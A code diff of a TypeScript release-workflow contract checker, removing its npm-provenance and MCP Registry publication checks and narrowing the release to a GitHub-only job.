-    latestTypeBindingIndex > latestStatusBindingIndex &&
-    snapshotPayloadIndex > latestTypeBindingIndex &&
-    exactRawfileIndex > snapshotPayloadIndex &&
-    latestRawfileIndex > exactRawfileIndex &&
-    evaluatorInvocationIndex > latestRawfileIndex &&
-    (run.match(/^[ \t]*assert_manifest_snapshots[ \t]*$/gmu) ?? []).length === 3 &&
-    publisherDownloadIndex > preparationIndex &&
-    publisherSizeIndex > publisherDownloadIndex &&
-    publisherHashIndex > publisherSizeIndex &&
-    publisherInventoryIndex > publisherHashIndex &&
-    publisherExtractionIndex > publisherInventoryIndex &&
-    mutationMatchCount(run.slice(convergenceIndex), '"$MCP_PUBLISHER_BIN" publish') === 0 &&
-    run.includes('CONVERGENCE_ACTION=$(registry_action "$CONVERGENCE_RESULT" confirmed retry)') &&
-    run.includes('if [ "$attempt" -lt 12 ]; then') &&
-    run.includes('deadline_timeout 11 10 "MCP Registry convergence wait" /bin/sleep 10') &&
-    mutationMatchCount(run, "MCP_REGISTRY_CONFIRMED=false") === 1 &&
-    mutationMatchCount(run, "MCP_REGISTRY_CONFIRMED=true") === 1 &&
-    mutationMatchCount(run, confirmedBlock) === 1 &&
-    !run.includes("node -e") &&
-    !run.includes('"$NODE_BIN" -e') &&
-    !/(?:^|[ \t])(?:delete|deprecate|undeprecate)(?:[ \t]|$)/mu.test(run) &&
-    mcpRegistryEvaluatorProblems(integrity).length === 0;
-  return workflowIsExact ? [] : [MCP_REGISTRY_WORKFLOW_CONTRACT_PROBLEM];
-}
-
-function mcpRegistryRunProblems(run: string, integrity: string): string[] {
-  return mcpRegistryStepProblems(
-    Object.freeze({
-      ...MCP_REGISTRY_EXACT_STEP_METADATA,
-      run
-    }),
-    integrity
-  );
-}
-
-function mcpRegistryContractProblems(steps: YamlRecord[], integrity: string, permissions: YamlRecord): string[] {
-  const registryIndices = steps
-    .map((step, index) => (step.name === MCP_REGISTRY_STEP_NAME ? index : -1))
-    .filter((index) => index >= 0);
-  const uploadIndex = steps.findIndex((step) => step.name === "Upload Basic MCPB asset, checksum, and provenance");
-  const registryIndex = registryIndices[0] ?? -1;
-  const splitStepInventory = [
-    "Download and verify exact release handoff",
-    "Assert reviewed privileged code identity",
-    MCP_REGISTRY_STEP_NAME
-  ];
-  const isSplitRegistryJob =
-    JSON.stringify(steps.map((step) => step.name)) === JSON.stringify(splitStepInventory) &&
-    registryIndex === steps.length - 1;
-  if (
-    permissions["id-token"] !== "write" ||
-    registryIndices.length !== 1 ||
-    registryIndex !== steps.length - 1 ||
-    (!isSplitRegistryJob && (uploadIndex < 0 || registryIndex !== uploadIndex + 1))
-  ) {
-    return [MCP_REGISTRY_WORKFLOW_CONTRACT_PROBLEM];
-  }
-  return mcpRegistryStepProblems(steps[registryIndex], integrity);
-}
-
-function npmProvenanceContractProblems(release: string, integrity: string): string[] {
-  const workflowProblems = npmProvenanceWorkflowProblems(release);
-  if (workflowProblems.length !== 0) return workflowProblems;
-  return npmProvenanceEvaluatorProblems(integrity);
-}
 
 function legacyMcpbContractProblems(inputs: {
   manifest: string;
@@ -9121,7 +7503,6 @@ function legacyMcpbContractProblems(inputs: {
   let lock: Record<string, unknown>;
   let pkg: Record<string, unknown>;
   let releaseSteps: Array<Record<string, unknown>>;
-  let releasePermissions: YamlRecord;
   let releaseTransactionFixture: string;
   try {
     manifest = JSON.parse(inputs.manifest) as Record<string, unknown>;
@@ -9130,7 +7511,6 @@ function legacyMcpbContractProblems(inputs: {
     const releaseDocument = yamlRecord(load(inputs.release));
     const releaseJob = yamlRecord(yamlRecord(releaseDocument?.jobs)?.publish);
     releaseSteps = yamlSteps(releaseJob ?? {});
-    releasePermissions = yamlRecord(releaseDocument?.permissions) ?? {};
     releaseTransactionFixture = releaseTransactionFixtureBody(releaseDocument);
   } catch {
     return ["MCPB manifest/package metadata and release workflow must parse"];
@@ -9148,8 +7528,6 @@ function legacyMcpbContractProblems(inputs: {
         .sort()
     : [];
   const args = Array.isArray(config?.args) ? config.args.filter((arg): arg is string => typeof arg === "string") : [];
-  problems.push(...npmProvenanceContractProblems(inputs.release, inputs.integrity));
-  problems.push(...mcpRegistryContractProblems(releaseSteps, inputs.integrity, releasePermissions));
   if (
     manifest.manifest_version !== "0.3" ||
     !String(manifest.$schema ?? "").includes("70fe3b34cd6dff1b3bba046638edc72a6467a4fb") ||
@@ -9187,240 +7565,6 @@ function legacyMcpbContractProblems(inputs: {
       "release state machine must preflight all deterministic assets before npm, then draft/upload/publish"
     );
   }
-  const npmPublishStep = namedStep(releaseSteps, "Publish with provenance or verify an exact prior publication");
-  const npmPublishRun = runBody(npmPublishStep);
-  const npmPublishEnv = yamlRecord(npmPublishStep?.env);
-  const uploadStep = namedStep(releaseSteps, "Upload Basic MCPB asset, checksum, and provenance");
-  const uploadWrapper = runBody(uploadStep);
-  const uploadEnv = yamlRecord(uploadStep?.env);
-  const expectedReleaseTransactionFixture = normalizedReleaseTransactionFixture(inputs.releaseTransaction);
-  const releaseTransactionHasCanonicalLf =
-    inputs.releaseTransaction.endsWith("\n") && !inputs.releaseTransaction.endsWith("\n\n");
-  const releaseTransactionSnapshot = releaseTransactionHasCanonicalLf ? inputs.releaseTransaction.slice(0, -1) : "";
-  const releaseTransactionHash = createHash("sha256").update(releaseTransactionSnapshot, "utf8").digest("hex");
-  const releaseTransactionIsPinned =
-    releaseTransactionHasCanonicalLf &&
-    inputs.releaseTransaction.startsWith(`set -euo pipefail\n${LOWERCASE_PROXY_UNSET}\n`) &&
-    !inputs.releaseTransaction.includes("${{") &&
-    !inputs.releaseTransaction.includes("GH_TOKEN=") &&
-    !inputs.releaseTransaction.includes("GITHUB_ENV") &&
-    releaseTransactionFixture === expectedReleaseTransactionFixture &&
-    uploadWrapper === releaseTransactionWrapper(releaseTransactionHash) &&
-    uploadEnv?.MCPB_RELEASE_REPOSITORY === `\${{ github.repository }}` &&
-    uploadEnv?.MCPB_RELEASE_CHANNEL === `\${{ steps.dist_tag.outputs.tag }}` &&
-    uploadEnv?.MCPB_RELEASE_WORKFLOW_SHA === `\${{ github.workflow_sha }}` &&
-    uploadWrapper.length <= GITHUB_RUN_CHARACTER_LIMIT;
-  const npmAssignmentLineCount = (name: string) =>
-    npmPublishRun
-      .split("\n")
-      .map((line) => line.trim())
-      .filter((line) => line.startsWith(`${name}=`)).length;
-  const npmStateInvocation = 'npm-state "$SOURCE_SHA" "$EXPECTED_INTEGRITY" "$VERSION" "$CHANNEL"';
-  const npmEnvPurgePattern =
-    "npm_config_registry|npm_config_@oomkapwn:registry|npm_config_proxy|npm_config_https_proxy|" +
-    "npm_config_ca|npm_config_cafile|npm_config_strict_ssl|npm_config_fetch_retries|" +
-    "npm_config_fetch_timeout|npm_config_userconfig|npm_config_globalconfig";
-  const npmReserveIndex = npmPublishRun.indexOf('require_job_reserve 4500 "npm publish"');
-  const npmPrewriteTagIndex = npmPublishRun.indexOf("\n  assert_remote_tag_identity", npmReserveIndex);
-  const npmPrewriteReadIndex = npmPublishRun.indexOf("if ! registry_read; then", npmPrewriteTagIndex);
-  const npmRehashIndex = npmPublishRun.indexOf(
-    'PRE_PUBLISH_INTEGRITY=$(tarball_sri "$PACKAGE_TARBALL")',
-    npmPrewriteReadIndex
-  );
-  const npmAttemptedIndex = npmPublishRun.indexOf("NPM_PUBLISH_ATTEMPTED=true", npmRehashIndex);
-  const npmPublishCwdIndex = npmPublishRun.indexOf(
-    'NPM_PUBLISH_CWD=$(/usr/bin/mktemp -d "$RUNNER_TEMP/enquire-npm-publish.XXXXXX")',
-    npmAttemptedIndex
-  );
-  const npmPublishCwdGuardIndex = npmPublishRun.indexOf(
-    '[ ! -d "$NPM_PUBLISH_CWD" ] || [ -L "$NPM_PUBLISH_CWD" ]',
-    npmPublishCwdIndex
-  );
-  const npmNonfatalIndex = npmPublishRun.indexOf("set +e", npmPublishCwdGuardIndex);
-  const npmPublishCdIndex = npmPublishRun.indexOf('cd "$NPM_PUBLISH_CWD" || exit 125', npmNonfatalIndex);
-  const npmPublishIndex = npmPublishRun.indexOf(MCPB_EXACT_NPM_PUBLISH_RUN, npmPublishCdIndex);
-  const npmExitCaptureIndex = npmPublishRun.indexOf("NPM_PUBLISH_EXIT=$?", npmPublishIndex);
-  const npmFatalIndex = npmPublishRun.indexOf("set -e", npmExitCaptureIndex);
-  const npmReadbackIndex = npmPublishRun.indexOf("for (( attempt=1; attempt<=12; attempt++ )); do", npmFatalIndex);
-  const npmFinalTagIndex = npmPublishRun.indexOf("\nassert_remote_tag_identity", npmReadbackIndex);
-  const npmTransactionOrderIsSafe =
-    npmReserveIndex >= 0 &&
-    npmPrewriteTagIndex > npmReserveIndex &&
-    npmPrewriteReadIndex > npmPrewriteTagIndex &&
-    npmRehashIndex > npmPrewriteReadIndex &&
-    npmAttemptedIndex > npmRehashIndex &&
-    npmPublishCwdIndex > npmAttemptedIndex &&
-    npmPublishCwdGuardIndex > npmPublishCwdIndex &&
-    npmNonfatalIndex > npmPublishCwdGuardIndex &&
-    npmPublishCdIndex > npmNonfatalIndex &&
-    npmPublishIndex > npmPublishCdIndex &&
-    npmExitCaptureIndex > npmPublishIndex &&
-    npmFatalIndex > npmExitCaptureIndex &&
-    npmReadbackIndex > npmFatalIndex &&
-    npmFinalTagIndex > npmReadbackIndex;
-  const npmReserveTiming = exactPositiveIntegerCaptures(
-    npmPublishRun,
-    /require_job_reserve ([0-9]+) "npm publish"/gu,
-    1
-  );
-  const npmTagReadLimit = exactPositiveIntegerCaptures(npmPublishRun, /local limit=([0-9]+)/gu, 1);
-  const npmTagReadKill = exactPositiveIntegerCaptures(
-    npmPublishRun,
-    /"\$TIMEOUT_BIN" --kill-after=([0-9]+)s "\$\{limit\}s" "\$GH_BIN"/gu,
-    1
-  );
-  const npmRegistryTiming = exactPositiveIntegerCaptures(
-    npmPublishRun,
-    /"\$TIMEOUT_BIN" --kill-after=([0-9]+)s ([0-9]+)s "\$CURL_BIN"/gu,
-    2
-  );
-  const npmPublishTiming = exactPositiveIntegerCaptures(
-    npmPublishRun,
-    /"\$TIMEOUT_BIN" --kill-after=([0-9]+)s ([0-9]+)s "\$NPM_BIN" publish "\$PACKAGE_TARBALL"/gu,
-    2
-  );
-  const npmReadbackTiming = exactPositiveIntegerCaptures(
-    npmPublishRun,
-    /for \(\( attempt=1; attempt<=([0-9]+); attempt\+\+ \)\); do/gu,
-    1
-  );
-  const npmSleepTiming = exactPositiveIntegerCaptures(npmPublishRun, /^\s*sleep ([0-9]+)$/gmu, 1);
-  const [npmReserveSeconds = 0] = npmReserveTiming ?? [];
-  const [npmTagReadLimitSeconds = 0] = npmTagReadLimit ?? [];
-  const [npmTagReadKillSeconds = 0] = npmTagReadKill ?? [];
-  const [npmRegistryKillSeconds = 0, npmRegistryTimeoutSeconds = 0] = npmRegistryTiming ?? [];
-  const [npmPublishKillSeconds = 0, npmPublishTimeoutSeconds = 0] = npmPublishTiming ?? [];
-  const [npmReadbackAttempts = 0] = npmReadbackTiming ?? [];
-  const [npmSleepSeconds = 0] = npmSleepTiming ?? [];
-  const npmTimingContractIsExact =
-    npmReserveTiming !== null &&
-    npmTagReadLimit !== null &&
-    npmTagReadKill !== null &&
-    npmRegistryTiming !== null &&
-    npmPublishTiming !== null &&
-    npmReadbackTiming !== null &&
-    npmSleepTiming !== null &&
-    (npmPublishRun.match(/^\s*assert_remote_tag_identity$/gmu) ?? []).length === 2;
-  const npmReserveCoversWorstCase =
-    npmTimingContractIsExact &&
-    npmReserveSeconds >=
-      2 * 3 * (npmTagReadLimitSeconds + npmTagReadKillSeconds) +
-        (npmRegistryTimeoutSeconds + npmRegistryKillSeconds) +
-        (npmPublishTimeoutSeconds + npmPublishKillSeconds) +
-        npmReadbackAttempts * (npmRegistryTimeoutSeconds + npmRegistryKillSeconds) +
-        (npmReadbackAttempts - 1) * npmSleepSeconds +
-        2700 +
-        300;
-  const npmPackPublishSurface = npmPublishRun
-    .split("\n")
-    .map((line) => line.trim())
-    .filter((line) => /\bnpm (?:pack|publish)\b/u.test(line) || /\$NPM_BIN"?\s+(?:pack|publish)\b/u.test(line));
-  const npmRegistryMutationCommands = npmPublishRun
-    .split("\n")
-    .map((line) => line.trim())
-    .filter((line) => /^(?:(?:command|exec)\s+)?(?:npm|"\$NPM_BIN"|\$NPM_BIN)\s+(?:dist-tag|unpublish)\b/u.test(line));
-  const npmPackPublishExpected = [
-    'require_job_reserve 4500 "npm publish"',
-    'echo "::error::npm publish scratch directory is missing, non-directory, or a symlink"',
-    MCPB_EXACT_NPM_PUBLISH_HEAD,
-    'echo "::warning::npm publish exited $NPM_PUBLISH_EXIT, but exact tarball SRI, channel, and tag postconditions prove publication completed"'
-  ];
-  const npmCommandSurfaceIsClosed =
-    JSON.stringify(npmPackPublishSurface) === JSON.stringify(npmPackPublishExpected) &&
-    (npmPublishRun.match(/\bnpm\b/gu) ?? []).length === 32 &&
-    (npmPublishRun.match(/\bNPM_BIN\b/gu) ?? []).length === 2 &&
-    !npmPublishRun.includes("--pack-destination");
-  const npmPublicationIsByteBound =
-    npmAssignmentLineCount("NPM_BIN") === 1 &&
-    npmAssignmentLineCount("NODE_BIN") === 1 &&
-    npmAssignmentLineCount("CURL_BIN") === 1 &&
-    npmAssignmentLineCount("TAR_BIN") === 0 &&
-    npmAssignmentLineCount("TIMEOUT_BIN") === 1 &&
-    npmAssignmentLineCount("PACKAGE_TARBALL") === 1 &&
-    npmAssignmentLineCount("PACKAGE_MANIFEST") === 1 &&
-    npmAssignmentLineCount("NPM_CONFIG_USERCONFIG") === 2 &&
-    npmAssignmentLineCount("NPM_PUBLISH_CWD") === 1 &&
-    npmAssignmentLineCount("NPM_ENV_UNSETS") === 1 &&
-    npmAssignmentLineCount("NPM_ENV_KEY_CANONICAL") === 2 &&
-    npmPublishEnv?.NODE_AUTH_TOKEN === `\${{ secrets.NPM_TOKEN }}` &&
-    npmPublishEnv?.NPM_CONFIG_REGISTRY === "https://registry.npmjs.org/" &&
-    npmPublishEnv?.NPM_CONFIG_GLOBALCONFIG === "/dev/null" &&
-    npmPublishEnv?.NPM_CONFIG_PROXY === "" &&
-    npmPublishEnv?.NPM_CONFIG_HTTPS_PROXY === "" &&
-    npmPublishEnv?.NPM_CONFIG_CAFILE === "" &&
-    npmPublishEnv?.NPM_CONFIG_CA === "" &&
-    npmPublishEnv?.NPM_CONFIG_STRICT_SSL === "true" &&
-    npmPublishEnv?.NPM_CONFIG_FETCH_TIMEOUT === "60000" &&
-    npmPublishEnv?.NPM_CONFIG_FETCH_RETRIES === "0" &&
-    npmPublishEnv?.NPM_ARTIFACT_RUN_ID === `\${{ steps.mcpb_candidate.outputs.build_run_id }}` &&
-    npmPublishEnv?.NPM_ARTIFACT_RUN_ATTEMPT === `\${{ steps.mcpb_candidate.outputs.npm_build_run_attempt }}` &&
-    npmPublishRun.includes('PACKAGE_URL="https://registry.npmjs.org/%40oomkapwn%2Fenquire-mcp"') &&
-    npmPublishRun.startsWith(
-      `set -euo pipefail\n${LOWERCASE_PROXY_UNSET}\n${NPM_LOWERCASE_PIN_BLOCK}\n` +
-        'GH_CONFIG_DIR=$(/usr/bin/mktemp -d "$RUNNER_TEMP/enquire-gh-config.XXXXXX")'
-    ) &&
-    mutationMatchCount(npmPublishRun, NPM_LOWERCASE_PIN_BLOCK) === 1 &&
-    npmPublishRun.includes('NPM_CONFIG_USERCONFIG=$(/usr/bin/mktemp "$RUNNER_TEMP/enquire-npmrc.XXXXXX")') &&
-    npmPublishRun.includes('npm_config_userconfig="$NPM_CONFIG_USERCONFIG"') &&
-    npmPublishRun.includes("export NPM_CONFIG_USERCONFIG npm_config_userconfig") &&
-    npmPublishRun.includes('chmod 600 "$NPM_CONFIG_USERCONFIG"') &&
-    npmPublishRun.includes("'registry=https://registry.npmjs.org/'") &&
-    npmPublishRun.includes(`'//registry.npmjs.org/:_authToken=\${NODE_AUTH_TOKEN}'`) &&
-    mutationMatchCount(npmPublishRun, "NPM_ENV_UNSETS=()") === 1 &&
-    npmPublishRun.includes("while IFS='=' read -r NPM_ENV_KEY _; do") &&
-    npmPublishRun.includes(`NPM_ENV_KEY_CANONICAL=\${NPM_ENV_KEY,,}`) &&
-    npmPublishRun.includes(`NPM_ENV_KEY_CANONICAL=\${NPM_ENV_KEY_CANONICAL//-/_}`) &&
-    npmPublishRun.includes('case "$NPM_ENV_KEY_CANONICAL" in') &&
-    mutationMatchCount(npmPublishRun, npmEnvPurgePattern) === 1 &&
-    npmPublishRun.includes('NPM_ENV_UNSETS+=("--unset=$NPM_ENV_KEY")') &&
-    npmPublishRun.includes("done < <(/usr/bin/env)") &&
-    npmPublishRun.includes('PACKUMENT=$(mktemp "$RUNNER_TEMP/enquire-npm-packument.XXXXXX")') &&
-    npmPublishRun.includes("registry_read() {") &&
-    npmPublishRun.includes('"$TIMEOUT_BIN" --kill-after=5s 35s "$CURL_BIN"') &&
-    npmPublishRun.includes("\"$CURL_BIN\" --disable --proxy ''") &&
-    npmPublishRun.includes("--connect-timeout 10 --max-time 30 --max-filesize 67108864 --retry 0") &&
-    npmPublishRun.includes("--proto '=https' --tlsv1.2") &&
-    npmPublishRun.includes('--header "Accept: application/json" --header "Cache-Control: no-cache"') &&
-    npmPublishRun.includes("--write-out '%{http_code}'") &&
-    npmPublishRun.includes('[ "$request_exit" -ne 0 ] || [ "$status" != "200" ]') &&
-    !npmPublishRun.includes("application/vnd.npm.install-v1+json") &&
-    npmPublishRun.includes("npm_snapshot() {") &&
-    npmPublishRun.includes(".name != $package") &&
-    npmPublishRun.includes("(.versions | has($version))") &&
-    npmPublishRun.includes('(."dist-tags" | has($channel)) as $channelPresent') &&
-    npmPublishRun.includes('($channelPresent and ($channelVersion == "-"))') &&
-    npmPublishRun.includes('gitHead: (if ($published | has("gitHead")) then $published.gitHead else null end)') &&
-    npmPublishRun.includes("integrity: $published.dist.integrity") &&
-    mutationMatchCount(npmPublishRun, NPM_RESERVE_DEADLINE_GUARD) === 1 &&
-    !npmPublishRun.includes("npm view ") &&
-    (npmPublishRun.match(/registry_read\(\) \{/g) ?? []).length === 1 &&
-    (npmPublishRun.match(/if ! registry_read; then/g) ?? []).length === 2 &&
-    (npmPublishRun.match(/if registry_read && NPM_POST_STATE=\$\(npm_snapshot\); then/g) ?? []).length === 1 &&
-    npmPublishRun.includes('PACKAGE_TARBALL="npm-package/enquire-mcp-npm.tgz"') &&
-    npmPublishRun.includes('PACKAGE_MANIFEST="npm-package/npm-package-manifest.json"') &&
-    npmPublishRun.includes('[ ! -f "$PACKAGE_TARBALL" ] || [ -L "$PACKAGE_TARBALL" ] ||') &&
-    npmPublishRun.includes('[ ! -f "$PACKAGE_MANIFEST" ] || [ -L "$PACKAGE_MANIFEST" ]') &&
-    npmPublishRun.includes('ARTIFACT_RECEIPT=$("$NODE_BIN" scripts/npm-package-artifact.mjs verify') &&
-    npmPublishRun.includes('"$PACKAGE_MANIFEST" "$PACKAGE_TARBALL" "$SOURCE_SHA"') &&
-    npmPublishRun.includes('"$NPM_ARTIFACT_RUN_ID" "$NPM_ARTIFACT_RUN_ATTEMPT")') &&
-    npmPublishRun.includes("EXPECTED_INTEGRITY=$(printf '%s' \"$ARTIFACT_RECEIPT\" | jq -er") &&
-    npmPublishRun.includes('.integrity | select(type == "string" and test("^sha512-') &&
-    npmPublishRun.includes(MCPB_NPM_TARBALL_SRI) &&
-    (npmPublishRun.match(/tarball_sri "\$PACKAGE_TARBALL"/g) ?? []).length === 1 &&
-    npmPublishRun.includes('[ "$PRE_PUBLISH_INTEGRITY" != "$EXPECTED_INTEGRITY" ]') &&
-    npmPublishRun.split(npmStateInvocation).length - 1 === 3 &&
-    mutationMatchCount(npmPublishRun, MCPB_EXACT_NPM_PUBLISH_RUN) === 1 &&
-    npmPublishRun.includes('NPM_PUBLISH_CWD=$(/usr/bin/mktemp -d "$RUNNER_TEMP/enquire-npm-publish.XXXXXX")') &&
-    npmPublishRun.includes('[ ! -d "$NPM_PUBLISH_CWD" ] || [ -L "$NPM_PUBLISH_CWD" ]') &&
-    npmPublishRun.includes('cd "$NPM_PUBLISH_CWD" || exit 125') &&
-    npmRegistryMutationCommands.length === 0 &&
-    npmPublishRun.includes("NPM_PUBLISH_ATTEMPTED=true") &&
-    npmPublishRun.includes("NPM_PUBLISH_EXIT=$?") &&
-    npmPublishRun.includes("npm exact SRI/channel state did not converge after 12 bounded reads") &&
-    npmPublishRun.includes("exact tarball SRI, channel, and tag postconditions prove publication completed") &&
-    npmCommandSurfaceIsClosed &&
-    npmTransactionOrderIsSafe &&
-    npmReserveCoversWorstCase;
   if (
     JSON.stringify(toolNames) !== JSON.stringify(BASIC_MCPB_TOOLS) ||
     JSON.stringify(manifest.prompts) !== "[]" ||
@@ -9635,15 +7779,6 @@ function legacyMcpbContractProblems(inputs: {
       "actions/workflows/ci.yml/runs?branch=main&event=push&head_sha=$SOURCE_SHA&per_page=100"
     ) ||
     inputs.release.includes("--status success") ||
-    !inputs.integrity.includes("export function evaluateNpmPublication") ||
-    !inputs.integrity.includes("expected npm source SHA must be one exact lowercase SHA-1") ||
-    !inputs.integrity.includes("isCanonicalSha512Sri") ||
-    !inputs.integrity.includes('decoded.toString("base64") === encoded') ||
-    !inputs.integrity.includes("expected npm tarball integrity must be one canonical SHA-512 SRI") ||
-    !inputs.integrity.includes('Object.hasOwn(state, "gitHead")') ||
-    !inputs.integrity.includes("state.gitHead !== null && !isExactSha1(state.gitHead)") ||
-    !inputs.integrity.includes("state.integrity !== expectedIntegrity") ||
-    !inputs.integrity.includes("evaluateNpmPublication(payload, first, second, process.argv[5], process.argv[6])") ||
     !inputs.integrity.includes("export function evaluateMcpbReleaseState") ||
     !inputs.integrity.includes("export function evaluateConvergentCount") ||
     !inputs.integrity.includes("export function evaluateReleaseChecks") ||
@@ -9690,7 +7825,7 @@ function legacyMcpbContractProblems(inputs: {
     !inputs.release.includes('\n              candidate "$SOURCE_SHA"') ||
     !inputs.release.includes("{workflow_run: $workflow_run, jobs: $jobs, artifacts: $artifacts}") ||
     !/node scripts\/check-release-integrity\.mjs \\\s+candidate/u.test(inputs.release) ||
-    (inputs.release.match(/node scripts\/check-release-integrity\.mjs release-state/g) ?? []).length !== 3 ||
+    (inputs.release.match(/node scripts\/check-release-integrity\.mjs release-state/g) ?? []).length !== 2 ||
     (inputs.release.match(/release-state "\$TAG" "\$EXPECTED_PRERELEASE"/g) ?? []).length !== 3 ||
     (inputs.release.match(/EXPECTED_RELEASE_NAME="\$TAG" EXPECTED_RELEASE_BODY="\$NOTES"/g) ?? []).length !== 3 ||
     mutationMatchCount(
@@ -9725,8 +7860,6 @@ function legacyMcpbContractProblems(inputs: {
     !inputs.release.includes("npm run mcpb:verify") ||
     !inputs.release.includes("Existing release provenance does not identify this source/artifact") ||
     !inputs.integrity.includes(`mcpb-basic-candidate-\${producerAttempt}`) ||
-    !npmPublicationIsByteBound ||
-    !inputs.release.includes("npm dist-tag $CHANNEL does not resolve to expected $EXPECTED_CHANNEL_VERSION") ||
     !inputs.release.includes("Existing release $TAG has incompatible tag, channel, or draft identity") ||
     (inputs.release.match(/releases\?per_page=100/g) ?? []).length < 4 ||
     !inputs.release.includes("assets?per_page=100") ||
@@ -9735,13 +7868,13 @@ function legacyMcpbContractProblems(inputs: {
     mutationMatchCount(inputs.release, MCPB_PREFLIGHT_ASSET_COMPARE) !== 1 ||
     inputs.release.includes("git ls-remote --tags origin") ||
     !remoteTagIdentityIsCanonical ||
-    (inputs.release.match(/assert_remote_tag_identity\(\) \{/g) ?? []).length !== 5 ||
-    (inputs.release.match(/git\/ref\/tags\/\$TAG/g) ?? []).length !== 10 ||
-    (inputs.release.match(/git\/tags\/\$TAG_OBJECT_SHA/g) ?? []).length !== 5 ||
-    (inputs.release.match(/TAG_REF_CONFIRM_JSON/g) ?? []).length !== 10 ||
-    (inputs.release.match(/\.sha == \$tag_object_sha and \.tag == \$tag/g) ?? []).length !== 5 ||
-    (inputs.release.match(/\.type == "commit" and \.sha == \$sha/g) ?? []).length !== 5 ||
-    (inputs.release.match(/\.type == "tag" and \.sha == \$sha/g) ?? []).length !== 5 ||
+    (inputs.release.match(/assert_remote_tag_identity\(\) \{/g) ?? []).length !== 3 ||
+    (inputs.release.match(/git\/ref\/tags\/\$TAG/g) ?? []).length !== 6 ||
+    (inputs.release.match(/git\/tags\/\$TAG_OBJECT_SHA/g) ?? []).length !== 3 ||
+    (inputs.release.match(/TAG_REF_CONFIRM_JSON/g) ?? []).length !== 6 ||
+    (inputs.release.match(/\.sha == \$tag_object_sha and \.tag == \$tag/g) ?? []).length !== 3 ||
+    (inputs.release.match(/\.type == "commit" and \.sha == \$sha/g) ?? []).length !== 3 ||
+    (inputs.release.match(/\.type == "tag" and \.sha == \$sha/g) ?? []).length !== 3 ||
     inputs.release.includes("target_commitish") ||
     inputs.release.includes("--target") ||
     !inputs.release.includes("--verify-tag") ||
@@ -9755,22 +7888,13 @@ function legacyMcpbContractProblems(inputs: {
     !inputs.release.includes('[ "$CONFIRM_UPLOAD_URL" != "$EXPECTED_UPLOAD_URL" ]') ||
     !inputs.release.includes(`UPLOAD_BASE=\${CONFIRM_UPLOAD_URL%%\\{*}`) ||
     !inputs.release.includes(
-      `https://uploads.github.com/repos/\${{ github.repository }}/releases/$RELEASE_ID/assets`
+      `https://uploads.github.com/repos/\${{ github.repository }}/releases/$RELEASE_ID/assets{?name,label}`
     ) ||
     !inputs.release.includes("ENCODED_NAME=$(printf '%s' \"$NAME\" | jq -sRr @uri)") ||
     !inputs.release.includes('--data-binary "@$LOCAL_ASSET"') ||
     inputs.release.includes("--hostname uploads.github.com") ||
-    (inputs.release.match(/node scripts\/check-release-integrity\.mjs channel-advance/g) ?? []).length !== 4 ||
+    (inputs.release.match(/node scripts\/check-release-integrity\.mjs channel-advance/g) ?? []).length !== 1 ||
     !inputs.release.includes("assert_stable_github_advance") ||
-    !inputs.release.includes("is not GitHub's latest release before npm publication") ||
-    !inputs.release.includes('"$VERSION" "$PUBLISHED_CHANNEL_VERSION" "$CHANNEL"') ||
-    !inputs.release.includes('"$VERSION" "$PRE_WRITE_CHANNEL_VERSION" "$CHANNEL"') ||
-    !inputs.release.includes('NPM_ACTION" = "reuse_superseded"') ||
-    !inputs.release.includes('EXPECTED_CHANNEL_VERSION="$PUBLISHED_CHANNEL_VERSION"') ||
-    !inputs.release.includes('EXPECTED_POST_ACTION="reuse_superseded"') ||
-    !inputs.release.includes('"$CONFIRMED_CHANNEL_VERSION" != "$EXPECTED_CHANNEL_VERSION"') ||
-    !inputs.release.includes('"$NPM_POST_ACTION" != "$EXPECTED_POST_ACTION"') ||
-    !inputs.release.includes(MCPB_NPM_CHANNEL_ADVANCE) ||
     (inputs.release.includes("gh release upload") && inputs.release.includes("--clobber")) ||
     githubReleaseTransactionProblems(inputs.release).length !== 0 ||
     !inputs.release.includes("SOURCE_SHA=$(git rev-parse HEAD)") ||
@@ -9811,8 +7935,6 @@ function mcpbSplitReleaseProblems(inputs: {
 }): string[] {
   const fail = (_stage: string) => [
     MCPB_SPLIT_RELEASE_CONTRACT_PROBLEM,
-    NPM_PROVENANCE_CONTRACT_PROBLEM,
-    MCP_REGISTRY_WORKFLOW_CONTRACT_PROBLEM,
     MCPB_RELEASE_STATE_CONTRACT_PROBLEM,
     MCPB_CI_ARTIFACT_CONTRACT_PROBLEM
   ];
@@ -9839,7 +7961,7 @@ function mcpbSplitReleaseProblems(inputs: {
   }
   if (document === null || jobs === null) return fail("document");
 
-  const splitJobIds = ["verify", "npm_publish", "github_release", "mcp_registry"] as const;
+  const splitJobIds = ["verify", "github_release"] as const;
   const exactArray = (value: unknown, expected: readonly string[]) =>
     Array.isArray(value) && JSON.stringify(value) === JSON.stringify(expected);
   const exactKeys = (value: YamlRecord | null, expected: readonly string[]) =>
@@ -9859,10 +7981,17 @@ function mcpbSplitReleaseProblems(inputs: {
     digest(
       JSON.stringify({
         SPLIT_CONTRACT_SHA256,
+        SPLIT_FORBIDDEN_PUBLICATION_MARKERS,
+        SPLIT_FULL_ARCHIVE_MANIFEST_BINDING,
+        SPLIT_GITHUB_RELEASE_NEEDS,
         SPLIT_HANDOFF_FILES,
+        SPLIT_RELEASE_ASSET_ASSIGNMENT_BODY,
+        SPLIT_RELEASE_ASSET_INVENTORY,
+        SPLIT_RELEASE_DIRECTIVE_PATH,
         SPLIT_REVIEWED_IDENTITY_BODIES,
         SPLIT_STEP_OWNERS,
-        SPLIT_VERIFY_OUTPUTS
+        SPLIT_VERIFY_OUTPUTS,
+        SPLIT_VERIFY_STEP_NAMES
       })
     ) !== SPLIT_PROJECTION_SHA256 ||
     digest(inputs.integrity) !== SPLIT_CONTRACT_SHA256.integritySource ||
@@ -9873,17 +8002,15 @@ function mcpbSplitReleaseProblems(inputs: {
     return fail("privileged-sources");
   }
   const verify = yamlRecord(jobs.verify);
-  const npmPublish = yamlRecord(jobs.npm_publish);
   const githubRelease = yamlRecord(jobs.github_release);
-  const mcpRegistry = yamlRecord(jobs.mcp_registry);
   if (
     verify === null ||
-    npmPublish === null ||
     githubRelease === null ||
-    mcpRegistry === null ||
     "publish" in jobs ||
+    "npm_publish" in jobs ||
+    "mcp_registry" in jobs ||
     !exactKeys(document, ["concurrency", "jobs", "name", "on", "permissions"]) ||
-    document.name !== "Release to npm" ||
+    document.name !== "Release to GitHub" ||
     !exactRecord(document.concurrency, { group: "release-publication", "cancel-in-progress": false }) ||
     JSON.stringify(Object.keys(jobs)) !== JSON.stringify(splitJobIds) ||
     !exactRecord(document.permissions, {}) ||
@@ -9894,27 +8021,6 @@ function mcpbSplitReleaseProblems(inputs: {
